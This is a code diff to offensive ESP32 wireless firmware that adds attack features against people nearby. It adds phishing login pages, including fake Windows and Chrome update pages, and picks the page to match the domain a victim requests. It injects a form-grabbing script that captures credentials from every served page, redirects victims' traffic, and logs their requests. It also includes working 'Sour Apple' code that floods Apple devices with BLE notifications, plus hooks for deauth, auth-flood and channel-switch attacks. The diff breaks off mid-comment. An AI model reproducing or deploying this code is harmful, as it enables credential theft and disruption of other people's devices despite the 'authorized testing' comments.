@@ -9,6 +9,7 @@
 #include <LittleFS.h>    // persist captured credentials to the 8MB flash
 #include <Update.h>      // OTA: flash a new firmware .bin over Wi-Fi
 #include <BLE.h>          // BLE scanner (ESP32 core 4.x unified BLE library)
+#include <esp_now.h>      // ESP-NOW flood (peer-to-peer 802.11 vendor action frames)
 #include <math.h>        // sinf/expf for the synthesized boot laugh
 #include "driver/rmt_rx.h"      // IR learn: StickS3 RX (GPIO42) must use RMT
 #include "driver/rmt_tx.h"      // IR replay: StickS3 TX (GPIO46) via RMT
@@ -75,7 +76,9 @@ enum AppState { ST_MENU_MAIN, ST_MENU_PORTAL, ST_MENU_DUCK, ST_MENU_CONFIG, ST_M
                 ST_MENU_RECON, ST_PROBE, ST_BEACON, ST_KARMA, ST_BLE_SCAN,
                 ST_BLE_SPAM, ST_NET_SCAN, ST_BLE_CLONE_PICK, ST_BLE_CLONE_RUN,
                 ST_PKT_MON, ST_DEAUTH_DET, ST_STATION_SNIFF, ST_PORT_SCAN,
-                ST_SSDP, ST_DNS_LOG, ST_PWNA_DET, ST_MENU_IR, ST_IR_LEARN, ST_IR_PICK };
+                ST_SSDP, ST_DNS_LOG, ST_PWNA_DET, ST_MENU_IR, ST_IR_LEARN, ST_IR_PICK,
+                ST_AUTH_FLOOD, ST_DEAUTH_STORM, ST_CSA_ATTACK, ST_SSID_FUZZ, ST_ESPNOW_FLOOD,
+                ST_BLE_FLOOD, ST_BLE_SOUR, ST_BLE_DETECT, ST_BLE_FUZZ };
 enum ScanPurpose { SCAN_TWIN, SCAN_SNIFF };
 enum Mood { MOOD_BORED, MOOD_HUNTING, MOOD_HAPPY, MOOD_THRILLED };
 enum VexEventType : uint8_t {
@@ -254,8 +257,8 @@ uint8_t autoRefresh = 15;              // dashboard auto-refresh seconds (0 = of
 // Captive-portal look: which login page index() serves to victims. 0 is the
 // built-in Facebook page; 1..4 are the ready-made templates in templates.h.
 // Operator-selectable from /settings, persisted to NVS. Authorized testing only.
-#define PORTAL_TPL_COUNT 6
-const char* PORTAL_TPL_NAMES[PORTAL_TPL_COUNT] = {"Facebook", "Google", "Microsoft", "Starlink", "Amazon", "Instagram"};
+#define PORTAL_TPL_COUNT 8
+const char* PORTAL_TPL_NAMES[PORTAL_TPL_COUNT] = {"Facebook", "Google", "Microsoft", "Starlink", "Amazon", "Instagram", "WinUpdate", "ChromeUpdate"};
 uint8_t portalTemplate = 0;
 
 String  duckSsid  = DUCK_SSID_DEF;     // WiFi Duck AP SSID (runtime-settable)
@@ -276,6 +279,23 @@ bool    staConnected = false;          // STA link is up right now
 
 // ---- MAC randomizer ----
 bool    macRandomize = false;         // randomize AP MAC on each portal start
+
+// ---- Smart Portal (auto-template matching by Host header) ----
+bool    smartPortal = false;          // when ON, index() checks Host and picks the template
+
+// ---- Evil Redirect ----
+bool    evilRedirect = false;         // when ON, 302 redirect all victim HTTP to redirectUrl
+String  redirectUrl;                  // target URL for evil redirect
+
+// ---- JS Inject (form-grabber on every served page) ----
+bool    jsInject = false;             // when ON, append a form-capture script to portal pages
+
+// ---- HTTP Logger (connected client request log) ----
+#define HTTPLOG_MAX 60
+struct HttpLogEntry { String method; String host; String uri; String ua; unsigned long ts; };
+HttpLogEntry httpLog[HTTPLOG_MAX];
+int     httpLogCount = 0;
+int     httpLogNext  = 0;             // ring write index
 
 // ---- BLE spam state ----
 enum BleSpamMode { SPAM_APPLE, SPAM_SAMSUNG, SPAM_GOOGLE, SPAM_WINDOWS, SPAM_ALL, SPAM_MODE_COUNT };
@@ -374,6 +394,51 @@ volatile bool pwnaNewHit = false;
 struct PwnaQPkt { char name[33]; uint8_t bssid[6]; int8_t rssi; };
 static PwnaQPkt  pwnaQ[PWNA_Q];
 static volatile int pwnaHead = 0, pwnaTail = 0;
+
+// ---- Auth Flood state ----
+unsigned long authFloodSent = 0;
+unsigned long lastAuthFlood = 0;
+int           authFloodTarget = -1;        // index into scanBssid[] / scanSsid[]
+
+// ---- Deauth Storm state ----
+unsigned long stormSent = 0;
+unsigned long lastStorm = 0;
+int           stormChIdx = 0;              // current channel-hop index
+
+// ---- CSA Attack state ----
+unsigned long csaSent = 0;
+unsigned long lastCsa = 0;
+int           csaTarget = -1;              // scan index
+uint8_t       csaNewChan = 13;             // channel to push clients toward
+
+// ---- SSID Fuzzer state ----
+unsigned long fuzzSent = 0;
+unsigned long lastFuzz = 0;
+
+// ---- ESP-NOW Flood state ----
+unsigned long espnowSent = 0;
+unsigned long lastEspnow = 0;
+bool          espnowInit = false;
+
+// ---- BLE Flood state ----
+unsigned long bleFloodSent = 0;
+unsigned long lastBleFlood = 0;
+
+// ---- BLE Sour Apple state ----
+unsigned long sourSent = 0;
+unsigned long lastSour = 0;
+int           sourMode = 0;                // 0=ProximityPair, 1=AirPods, 2=AppleTV, 3=NewDevice
+#define SOUR_MODE_COUNT 4
+static const char* SOUR_MODE_NAMES[] = {"ProximityPair","AirPods","AppleTV","NewDevice"};
+
+// ---- BLE Detect (tracker/skimmer hunter) state ----
+int           detectAlerts = 0;            // new detections since start
+int           detectLastThreats = 0;       // threat count at last loop tick
+unsigned long lastDetectRedraw = 0;
+
+// ---- BLE Fuzzer state ----
+unsigned long bleFuzzSent = 0;
+unsigned long lastBleFuzz = 0;
 
 // ---- WiFi Duck execution state (non-blocking DuckyScript interpreter) ----
 String   duckScript;                   // the script text currently being run
@@ -903,6 +968,10 @@ void loadSettings() {
   webhookUrl  = prefs.getString("whurl", "");
   webhookOn   = prefs.getBool("whon", false);
   macRandomize = prefs.getBool("macrand", false);
+  smartPortal  = prefs.getBool("smartp", false);
+  jsInject     = prefs.getBool("jsinj", false);
+  evilRedirect = prefs.getBool("evilrdr", false);
+  redirectUrl  = prefs.getString("rdrurl", "");
   skullLifeSessions   = prefs.getUInt("sk_sessions", 0);
   skullLifeEpochs     = prefs.getUInt("sk_epochs", 0);
   skullLifeHuntingSec = prefs.getUInt("sk_hunt_s", 0);
@@ -945,6 +1014,10 @@ void saveSettings() {
   prefs.putString("whurl", webhookUrl);
   prefs.putBool("whon", webhookOn);
   prefs.putBool("macrand", macRandomize);
+  prefs.putBool("smartp", smartPortal);
+  prefs.putBool("jsinj", jsInject);
+  prefs.putBool("evilrdr", evilRedirect);
+  prefs.putString("rdrurl", redirectUrl);
   prefs.end();
 }
 
@@ -1790,6 +1863,17 @@ String dashboardPage() {
   rt("&#128203;", "DNS Logger", dnsLogOn, dnsLogCount>0, mDns.c_str(), "Portal domain capture");
   rt("&#128123;", "Pwnagotchi Det", appState==ST_PWNA_DET, pwnaCount>0, mPwn.c_str(), "Pwnagotchi beacon scan");
   rt("&#128308;", "IR Lab", appState==ST_IR_LEARN, irSavedCount()>0, String(irSavedCount()).c_str(), "Learn / save / replay IR");
+  String mAuth = String(authFloodSent), mStorm = String(stormSent), mCsa = String(csaSent), mFuzz = String(fuzzSent), mEspn = String(espnowSent);
+  rt("&#128274;", "Auth Flood", appState==ST_AUTH_FLOOD, authFloodSent>0, mAuth.c_str(), "Open-auth frame flood");
+  rt("&#127786;", "Deauth Storm", appState==ST_DEAUTH_STORM, stormSent>0, mStorm.c_str(), "Multi-target deauth sweep");
+  rt("&#128225;", "CSA Attack", appState==ST_CSA_ATTACK, csaSent>0, mCsa.c_str(), "Channel Switch Announcement");
+  rt("&#128163;", "SSID Fuzzer", appState==ST_SSID_FUZZ, fuzzSent>0, mFuzz.c_str(), "Malformed SSID beacons");
+  rt("&#128225;", "ESPNOW Flood", appState==ST_ESPNOW_FLOOD, espnowSent>0, mEspn.c_str(), "ESP-NOW broadcast flood");
+  String mBFlood = String(bleFloodSent), mSour = String(sourSent), mDetect = String(detectAlerts), mBFuzz = String(bleFuzzSent);
+  rt("&#128165;", "BLE Flood", appState==ST_BLE_FLOOD, bleFloodSent>0, mBFlood.c_str(), "BLE advertisement saturation");
+  rt("&#127822;", "Sour Apple", appState==ST_BLE_SOUR, sourSent>0, mSour.c_str(), "Apple Nearby notification storm");
+  rt("&#128270;", "BLE Detect", appState==ST_BLE_DETECT, detectAlerts>0, mDetect.c_str(), "Tracker/skimmer hunter");
+  rt("&#128163;", "BLE Fuzzer", appState==ST_BLE_FUZZ, bleFuzzSent>0, mBFuzz.c_str(), "Malformed BLE adverts");
 
   h += "</div>"; // rgrid
 
@@ -1840,6 +1924,21 @@ String dashboardPage() {
        "<div id=\"rlog\" style=\"display:none;max-height:260px;overflow-y:auto;font-size:11px;"
        "background:#0a0304;border:1px solid var(--line);border-radius:8px;padding:10px;margin-top:10px\"></div>"
        "</div>";
+
+  // Post-Connection Escalation: status panel + HTTP Logger viewer
+  h += "<div class=\"card\" style=\"margin-top:12px\"><h2>&#127919; Post-Connection</h2>"
+       "<p style=\"color:var(--mut);font-size:12px;margin:0 0 10px\">"
+       "Escalation tools active on connected victims. Toggle them in <a href=\"/settings\" style=\"color:#ff8a8a\">Settings</a>.</p>"
+       "<div class=\"row\"><span class=\"l\">Smart Portal</span><span class=\"r\" style=\"color:" + String(smartPortal ? "var(--ok)" : "var(--mut)") + "\">" + String(smartPortal ? "ON" : "OFF") + "</span></div>"
+       "<div class=\"row\"><span class=\"l\">JS Form Inject</span><span class=\"r\" style=\"color:" + String(jsInject ? "var(--ok)" : "var(--mut)") + "\">" + String(jsInject ? "ON" : "OFF") + "</span></div>"
+       "<div class=\"row\"><span class=\"l\">Evil Redirect</span><span class=\"r\" style=\"color:" + String(evilRedirect ? "var(--ok)" : "var(--mut)") + "\">" + String(evilRedirect ? "ON" : "OFF") + "</span></div>"
+       "<div class=\"row\"><span class=\"l\">HTTP Logger</span><span class=\"r\">" + String(httpLogCount) + " requests logged</span></div>"
+       "<div style=\"margin-top:10px\">"
+       "<a class=\"btn sm primary\" onclick=\"loadHttpLog()\" href=\"#\" id=\"hlog-btn\">&#128203; Load HTTP log</a>"
+       "</div>"
+       "<div id=\"hlog\" style=\"display:none;max-height:300px;overflow-y:auto;font-size:11px;"
+       "background:#0a0304;border:1px solid var(--line);border-radius:8px;padding:10px;margin-top:10px\">"
+       "</div></div>";
 
   // IR Lab: saved raw captures (learned on the LCD) with replay/delete/export.
   h += "<div class=\"card\" style=\"margin-top:12px\"><h2>&#128308; IR Crypt</h2>"
@@ -1983,6 +2082,16 @@ String dashboardPage() {
        "fetch('/api/ir/'+a,{method:'POST',headers:{'Content-Type':'application/x-www-form-urlencoded'},"
        "body:'slot='+slot}).then(r=>r.json()).then(d=>{alert(d.ok?(a=='replay'?'IR sent':'Deleted'):'IR error');"
        "if(a=='delete')location.reload();}).catch(()=>alert('IR error'));return false;}";
+  h += "function loadHttpLog(){var b=document.getElementById('hlog-btn'),d=document.getElementById('hlog');"
+       "if(!b||!d)return false;b.textContent='Loading...';d.style.display='block';d.innerHTML='Fetching...';"
+       "fetch('/api/httplog').then(r=>r.json()).then(j=>{b.textContent='\\u{1F4CB} Load HTTP log';"
+       "if(!j.entries||!j.entries.length){d.innerHTML='No victim requests logged yet.';return;}"
+       "var t='<table class=ntbl><tr><td><b>Age</b></td><td><b>Method</b></td><td><b>Host</b></td>"
+       "<td><b>URI</b></td><td><b>UA</b></td></tr>';"
+       "j.entries.forEach(e=>{t+='<tr><td>'+e.age_sec+'s</td><td>'+e.method+'</td><td>'+e.host+'</td>"
+       "<td style=\"word-break:break-all\">'+e.uri+'</td><td style=\"max-width:200px;overflow:hidden;text-overflow:ellipsis\">'+(e.ua||'')+'</td></tr>';});"
+       "d.innerHTML='<b>'+j.count+' requests</b> (showing last '+j.entries.length+')<br>'+t+'</table>';"
+       "}).catch(()=>{d.innerHTML='Error loading log';b.textContent='\\u{1F4CB} Load HTTP log';});return false;}";
   h += "var bleDevs=[];"
        "function bleEsc(s){return String(s==null?'':s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/\"/g,'&quot;');}"
        "function bleLoad(){var b=document.getElementById('bscan'),l=document.getElementById('blog');"
@@ -2115,7 +2224,8 @@ String settingsPage(bool saved) {
     "<div class=\"row\"><label>Captive portal template</label><select name=\"ptpl\">"
     + opt(0, portalTemplate, PORTAL_TPL_NAMES[0]) + opt(1, portalTemplate, PORTAL_TPL_NAMES[1])
     + opt(2, portalTemplate, PORTAL_TPL_NAMES[2]) + opt(3, portalTemplate, PORTAL_TPL_NAMES[3])
-    + opt(4, portalTemplate, PORTAL_TPL_NAMES[4]) + opt(5, portalTemplate, PORTAL_TPL_NAMES[5]) +
+    + opt(4, portalTemplate, PORTAL_TPL_NAMES[4]) + opt(5, portalTemplate, PORTAL_TPL_NAMES[5])
+    + opt(6, portalTemplate, PORTAL_TPL_NAMES[6]) + opt(7, portalTemplate, PORTAL_TPL_NAMES[7]) +
     "</select><p class=\"hint\">The login page shown to victims who join the Wi-Fi.</p></div>"
     "</div>"
 
@@ -2195,6 +2305,20 @@ String settingsPage(bool saved) {
     + String(staConnected ? "&#9989; Connected" : "&#10060; Not connected") + "</div></div>"
     "</div>"
 
+    // --- Post-Connection Escalation ---
+    "<div class=\"card\">"
+    "<div class=\"sec\">&#127919; Post-Connection</div>"
+    "<div class=\"row chk\"><input type=\"checkbox\" name=\"smartportal\" " + String(smartPortal ? "checked" : "") + ">"
+    "<span>Smart Portal<span class=\"sub\">Auto-detect victim's target domain (Host header) and serve a matching phishing template.</span></span></div>"
+    "<div class=\"row chk\"><input type=\"checkbox\" name=\"jsinject\" " + String(jsInject ? "checked" : "") + ">"
+    "<span>JS Form Inject<span class=\"sub\">Silently inject a form-capture script into every portal page; grabs credentials from any &lt;form&gt; submit.</span></span></div>"
+    "<div class=\"row chk\"><input type=\"checkbox\" name=\"evilredir\" " + String(evilRedirect ? "checked" : "") + ">"
+    "<span>Evil Redirect<span class=\"sub\">302-redirect all victim HTTP requests to a custom URL (excludes admin/API paths).</span></span></div>"
+    "<div class=\"row\"><label>Redirect URL</label>"
+    "<input type=\"text\" name=\"redirurl\" maxlength=\"255\" value=\"" + attrEsc(redirectUrl) + "\">"
+    "<p class=\"hint\">Target URL for Evil Redirect (e.g. https://example.com/phish). Only used when Evil Redirect is enabled.</p></div>"
+    "</div>"
+
     "<div class=\"bar\"><button class=\"btn primary\" type=\"submit\">&#128190; Save</button>"
     "<a class=\"btn\" href=\"/admin\">Back</a></div>"
     "</form>"
@@ -2267,6 +2391,13 @@ bool applySettings() {
     }
   }
 
+  // Post-connection escalation toggles
+  smartPortal  = webServer.hasArg("smartportal");
+  jsInject     = webServer.hasArg("jsinject");
+  evilRedirect = webServer.hasArg("evilredir");
+  String rurl  = webServer.arg("redirurl"); rurl = rurl.substring(0, 255);
+  if (rurl.length() > 0) redirectUrl = rurl;
+
   applyBrightness();
   applyVolume();
   if (rotChanged) {
@@ -2279,15 +2410,67 @@ bool applySettings() {
  
 // Serve the captive-portal login page the operator selected. 0 = the built-in
 // Facebook page below; 1..4 = the ready-made templates in templates.h.
-String index() {
-  switch (portalTemplate) {
+String templateByIndex(int idx) {
+  switch (idx) {
     case 1:  return String(TPL_GOOGLE);
     case 2:  return String(TPL_MICROSOFT);
     case 3:  return String(TPL_STARLINK);
     case 4:  return String(TPL_AMAZON);
     case 5:  return tplInstagram();
+    case 6:  return String(TPL_WINUPDATE);
+    case 7:  return String(TPL_CHROMEUPDATE);
     default: return tplFacebook();
   }
+}
+
+// Smart Portal: detect the requested domain from the Host header and serve
+// the template whose brand matches. Falls back to the operator-selected default.
+int smartTemplateForHost(const String &host) {
+  String h = host; h.toLowerCase();
+  if (h.indexOf("google") >= 0 || h.indexOf("gmail") >= 0 || h.indexOf("youtube") >= 0)   return 1;
+  if (h.indexOf("microsoft") >= 0 || h.indexOf("outlook") >= 0 || h.indexOf("live") >= 0 || h.indexOf("office") >= 0) return 2;
+  if (h.indexOf("starlink") >= 0) return 3;
+  if (h.indexOf("amazon") >= 0 || h.indexOf("aws") >= 0)   return 4;
+  if (h.indexOf("instagram") >= 0 || h.indexOf("ig.") >= 0) return 5;
+  if (h.indexOf("facebook") >= 0 || h.indexOf("fb.") >= 0 || h.indexOf("meta.") >= 0) return 0;
+  if (h.indexOf("update") >= 0 || h.indexOf("download") >= 0) return 6;
+  return -1;
+}
+
+// JS Inject: a tiny form-capture script that hooks all <form> submits and
+// POSTs the data to /post (our capture endpoint) before allowing the submit.
+static const char JS_INJECT_SNIPPET[] =
+  "<script>"
+  "document.addEventListener('submit',function(e){"
+    "var f=e.target,d=new FormData(f);"
+    "if(!f.action||f.action.indexOf('/post')<0){"
+      "var x=new XMLHttpRequest();"
+      "x.open('POST','/post',true);"
+      "x.setRequestHeader('Content-Type','application/x-www-form-urlencoded');"
+      "var p=[];d.forEach(function(v,k){p.push(encodeURIComponent(k)+'='+encodeURIComponent(v))});"
+      "x.send(p.join('&'));"
+    "}"
+  "},true);"
+  "</script>";
+
+String injectJs(const String &page) {
+  if (!jsInject) return page;
+  int pos = page.lastIndexOf("</body>");
+  if (pos < 0) pos = page.lastIndexOf("</html>");
+  if (pos < 0) return page + String(JS_INJECT_SNIPPET);
+  return page.substring(0, pos) + String(JS_INJECT_SNIPPET) + page.substring(pos);
+}
+
+String index() {
+  String page;
+  if (smartPortal) {
+    String host = webServer.hostHeader();
+    int tpl = smartTemplateForHost(host);
+    page = (tpl >= 0) ? templateByIndex(tpl) : templateByIndex(portalTemplate);
+  } else {
+    page = templateByIndex(portalTemplate);
+  }
+  return injectJs(page);
 }
 
 String tplFacebook() {
@@ -4562,6 +4745,29 @@ void registerRoutes() {
     j += ",\"ble_trackers\":" + String(bleTrackerCount());
     j += ",\"ble_last_scan_age\":" + String(bleLastScanAgeSec());
     j += ",\"events\":" + String(evCount);
+    j += ",\"auth_flood\":" + String(appState == ST_AUTH_FLOOD ? "true" : "false");
+    j += ",\"auth_flood_sent\":" + String(authFloodSent);
+    j += ",\"deauth_storm\":" + String(appState == ST_DEAUTH_STORM ? "true" : "false");
+    j += ",\"storm_sent\":" + String(stormSent);
+    j += ",\"csa_attack\":" + String(appState == ST_CSA_ATTACK ? "true" : "false");
+    j += ",\"csa_sent\":" + String(csaSent);
+    j += ",\"ssid_fuzz\":" + String(appState == ST_SSID_FUZZ ? "true" : "false");
+    j += ",\"fuzz_sent\":" + String(fuzzSent);
+    j += ",\"espnow_flood\":" + String(appState == ST_ESPNOW_FLOOD ? "true" : "false");
+    j += ",\"espnow_sent\":" + String(espnowSent);
+    j += ",\"ble_flood\":" + String(appState == ST_BLE_FLOOD ? "true" : "false");
+    j += ",\"ble_flood_sent\":" + String(bleFloodSent);
+    j += ",\"sour_apple\":" + String(appState == ST_BLE_SOUR ? "true" : "false");
+    j += ",\"sour_sent\":" + String(sourSent);
+    j += ",\"ble_detect\":" + String(appState == ST_BLE_DETECT ? "true" : "false");
+    j += ",\"detect_alerts\":" + String(detectAlerts);
+    j += ",\"ble_fuzz\":" + String(appState == ST_BLE_FUZZ ? "true" : "false");
+    j += ",\"ble_fuzz_sent\":" + String(bleFuzzSent);
+    j += ",\"smart_portal\":" + String(smartPortal ? "true" : "false");
+    j += ",\"js_inject\":" + String(jsInject ? "true" : "false");
+    j += ",\"evil_redirect\":" + String(evilRedirect ? "true" : "false");
+    j += ",\"redirect_url\":" + jsonStr(redirectUrl);
+    j += ",\"http_log_count\":" + String(httpLogCount);
     j += "}";
     webServer.send(HTTP_CODE, "application/json", j);
   });
@@ -4784,9 +4990,27 @@ void registerRoutes() {
     webServer.send(HTTP_CODE, "application/json", bleListJson());
   });
 
+  // ---- HTTP Logger API: last N client requests (operator-only) ----
+  webServer.on("/api/httplog", []() {
+    if (!requireAuth()) return;
+    String j = "{\"count\":" + String(httpLogCount) + ",\"entries\":[";
+    int total = min(httpLogCount, HTTPLOG_MAX);
+    for (int i = 0; i < total; i++) {
+      int idx = (httpLogNext - total + i + HTTPLOG_MAX) % HTTPLOG_MAX;
+      HttpLogEntry &e = httpLog[idx];
+      if (i) j += ",";
+      j += "{\"method\":" + jsonStr(e.method) + ",\"host\":" + jsonStr(e.host)
+         + ",\"uri\":" + jsonStr(e.uri) + ",\"ua\":" + jsonStr(e.ua)
+         + ",\"age_sec\":" + String((millis() - e.ts) / 1000) + "}";
+    }
+    j += "]}";
+    webServer.send(HTTP_CODE, "application/json", j);
+  });
+
   // Everything else: the WiFi Duck panel while the Duck is active, otherwise
-  // the captive-portal login page.
+  // the captive-portal login page. Also: HTTP logger, DNS logger, evil redirect.
   webServer.onNotFound([]() {
+    // DNS Logger: capture the Host header of every request
     if (dnsLogOn) {
       String host = webServer.hostHeader();
       if (host.length() > 0) {
@@ -4795,11 +5019,35 @@ void registerRoutes() {
         if (host != APIP.toString()) dnsLogCapture(host);
       }
     }
+
+    // HTTP Logger: log every request from victims
+    {
+      HttpLogEntry &e = httpLog[httpLogNext];
+      e.method = (webServer.method() == HTTP_POST) ? "POST" : "GET";
+      e.host = webServer.hostHeader();
+      e.uri = webServer.uri();
+      e.ua = webServer.header("User-Agent");
+      if (e.ua.length() > 80) e.ua = e.ua.substring(0, 80);
+      e.ts = millis();
+      httpLogNext = (httpLogNext + 1) % HTTPLOG_MAX;
+      if (httpLogCount < HTTPLOG_MAX) httpLogCount++;
+    }
+
+    // Evil Redirect: 302 all victim HTTP to a configured URL
+    if (evilRedirect && redirectUrl.length() > 0 && activeProject == PROJ_PORTAL && !twinActive) {
+      String uri = webServer.uri();
+      if (uri != "/post" && uri != "/admin" && uri != "/settings" && !uri.startsWith("/api/")) {
+        webServer.sendHeader("Location", redirectUrl);
+        webServer.send(302, "text/plain", "");
+        return;
+      }
+    }
+
     if (activeProject == PROJ_DUCK) {
       if (!requireAuth()) return;
       webServer.send(HTTP_CODE, "text/html", duckPanel());
     } else if (twinActive) {
-      webServer.send(HTTP_CODE, "text/html", twinIndex());  // router-update Wi-Fi phish
+      webServer.send(HTTP_CODE, "text/html", injectJs(twinIndex()));
     } else {
       webServer.send(HTTP_CODE, "text/html", index());
     }
@@ -5841,6 +6089,343 @@ void stopBleSpam() {
   }
 }
 
+// ======================= BLE Flood (raw advertisement saturation) =======================
+// Floods random BLE advertisements at maximum rate to overwhelm nearby BLE
+// scanners. Unlike BLE Spam (vendor-specific popups), this sends pure noise.
+
+void drawBleFloodScreen() {
+  fillBgBand(0, 135);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("BLE FLOOD", 112, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  M5.Lcd.drawString("Max-rate random BLE adverts", 8, 34);
+  M5.Lcd.drawString("Random company IDs, names, data", 8, 48);
+  M5.Lcd.drawString("Saturates nearby BLE scanners", 8, 60);
+
+  M5.Lcd.fillRoundRect(8, 78, 224, 34, 8, C_CARD);
+  M5.Lcd.setTextColor(C_MUTED, C_CARD);
+  M5.Lcd.drawString("ADVERTS FLOODED", 16, 84);
+  M5.Lcd.setTextSize(3);
+  M5.Lcd.setTextColor(C_COUNT, C_CARD);
+  M5.Lcd.drawString(String(bleFloodSent), 16, 93);
+
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString("holdB:back", 6, 134);
+  drawBloodFrame();
+}
+
+void startBleFlood() {
+  bleFloodSent = 0; lastBleFlood = 0;
+  appState = ST_BLE_FLOOD;
+  BLE.begin("");
+  lastTick = millis();
+  drawBleFloodScreen();
+}
+
+void stopBleFlood() {
+  BLE.getAdvertising().stop();
+  BLE.end();
+}
+
+// ======================= BLE Sour Apple (Apple Nearby notification storm) =======================
+// Sends crafted Apple BLE proximity pairing packets at maximum rate, triggering
+// continuous Nearby notifications on iOS devices. Based on the AppleJuice technique.
+// Sub-modes target different Apple subsystems. Authorized testing only.
+// Note: iOS 17.2+ mitigated the DoS aspect; still useful for testing older devices.
+
+static const uint8_t SOUR_PROXIMITY_MODELS[][2] = {
+  {0x01,0x01},{0x05,0x01},{0x06,0x01},{0x07,0x01},{0x09,0x01},
+  {0x0A,0x01},{0x0B,0x01},{0x0C,0x01},{0x0D,0x01},{0x0E,0x01},
+  {0x0F,0x01},{0x10,0x01},{0x11,0x01},{0x12,0x01},{0x13,0x01},
+  {0x14,0x01},{0x17,0x01},{0x01,0x06},{0x05,0x06},{0x06,0x06},
+};
+#define SOUR_PROX_N (sizeof(SOUR_PROXIMITY_MODELS)/sizeof(SOUR_PROXIMITY_MODELS[0]))
+
+static const uint8_t SOUR_AIRPODS_MODELS[][2] = {
+  {0x02,0x20},{0x0E,0x20},{0x0A,0x20},{0x0F,0x20},{0x13,0x20},
+  {0x14,0x20},{0x0B,0x20},{0x0C,0x20},{0x11,0x20},{0x12,0x20},
+};
+#define SOUR_AIRPODS_N (sizeof(SOUR_AIRPODS_MODELS)/sizeof(SOUR_AIRPODS_MODELS[0]))
+
+void sourSendProximityPair() {
+  int idx = random(SOUR_PROX_N);
+  uint8_t data[25];
+  data[0] = 0x07; data[1] = 0x0F; data[2] = 0x03;
+  data[3] = SOUR_PROXIMITY_MODELS[idx][0];
+  data[4] = SOUR_PROXIMITY_MODELS[idx][1];
+  for (int i = 5; i < 25; i++) data[i] = random(256);
+  data[5] = 0x00; data[6] = 0x00; data[7] = 0x10;
+  BLEAdvertisementData ad;
+  ad.setFlags(BLEAdvFlag::GeneralDisc | BLEAdvFlag::BrEdrNotSupported);
+  ad.setManufacturerData(0x004C, data, 25);
+  BLEAdvertising adv = BLE.getAdvertising();
+  adv.setAdvertisementData(ad);
+  adv.start();
+  delay(20);
+  adv.stop();
+}
+
+void sourSendAirpods() {
+  int idx = random(SOUR_AIRPODS_N);
+  uint8_t data[25];
+  data[0] = 0x07; data[1] = 0x19;
+  data[2] = SOUR_AIRPODS_MODELS[idx][0];
+  data[3] = SOUR_AIRPODS_MODELS[idx][1];
+  data[4] = 0x55; data[5] = 0x01;
+  for (int i = 6; i < 25; i++) data[i] = random(256);
+  BLEAdvertisementData ad;
+  ad.setFlags(BLEAdvFlag::GeneralDisc | BLEAdvFlag::BrEdrNotSupported);
+  ad.setManufacturerData(0x004C, data, 25);
+  BLEAdvertising adv = BLE.getAdvertising();
+  adv.setAdvertisementData(ad);
+  adv.start();
+  delay(20);
+  adv.stop();
+}
+
+void sourSendAppleTV() {
+  uint8_t data[25];
+  data[0] = 0x07; data[1] = 0x19;
+  data[2] = 0x07; data[3] = 0x06;
+  data[4] = 0x55; data[5] = 0x01;
+  for (int i = 6; i < 25; i++) data[i] = random(256);
+  BLEAdvertisementData ad;
+  ad.setFlags(BLEAdvFlag::GeneralDisc | BLEAdvFlag::BrEdrNotSupported);
+  ad.setManufacturerData(0x004C, data, 25);
+  BLEAdvertising adv = BLE.getAdvertising();
+  adv.setAdvertisementData(ad);
+  adv.start();
+  delay(20);
+  adv.stop();
+}
+
+void sourSendNewDevice() {
+  uint8_t data[25];
+  data[0] = 0x10; data[1] = 0x06; data[2] = 0x01;
+  for (int i = 3; i < 25; i++) data[i] = random(256);
+  BLEAdvertisementData ad;
+  ad.setFlags(BLEAdvFlag::GeneralDisc | BLEAdvFlag::BrEdrNotSupported);
+  ad.setManufacturerData(0x004C, data, 25);
+  BLEAdvertising adv = BLE.getAdvertising();
+  adv.setAdvertisementData(ad);
+  adv.start();
+  delay(20);
+  adv.stop();
+}
+
+void sourTick() {
+  if (millis() - lastSour < 30) return;
+  lastSour = millis();
+  switch (sourMode) {
+    case 0: sourSendProximityPair(); break;
+    case 1: sourSendAirpods(); break;
+    case 2: sourSendAppleTV(); break;
+    case 3: sourSendNewDevice(); break;
+  }
+  sourSent++;
+}
+
+void drawSourScreen() {
+  fillBgBand(0, 135);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("SOUR APPLE", 112, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_ACCENT2, C_BG);
+  M5.Lcd.drawString("Mode: " + String(SOUR_MODE_NAMES[sourMode]), 8, 34);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  M5.Lcd.drawString("Apple Nearby notification storm", 8, 48);
+  M5.Lcd.drawString("BtnA: mode  holdB: stop", 8, 60);
+
+  M5.Lcd.fillRoundRect(8, 78, 224, 34, 8, C_CARD);
+  M5.Lcd.setTextColor(C_MUTED, C_CARD);
+  M5.Lcd.drawString("NOTIFICATIONS SENT", 16, 84);
+  M5.Lcd.setTextSize(3);
+  M5.Lcd.setTextColor(C_COUNT, C_CARD);
+  M5.Lcd.drawString(String(sourSent), 16, 93);
+
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString("holdB:back", 6, 134);
+  drawBloodFrame();
+}
+
+void startSourApple() {
+  sourSent = 0; lastSour = 0; sourMode = 0;
+  appState = ST_BLE_SOUR;
+  BLE.begin("");
+  lastTick = millis();
+  drawSourScreen();
+}
+
+void stopSourApple() {
+  BLE.getAdvertising().stop();
+  BLE.end();
+}
+
+// ======================= BLE Detect (tracker/skimmer hunter) =======================
+// Focused hunting mode: scans BLE, filters to show ONLY devices classified as
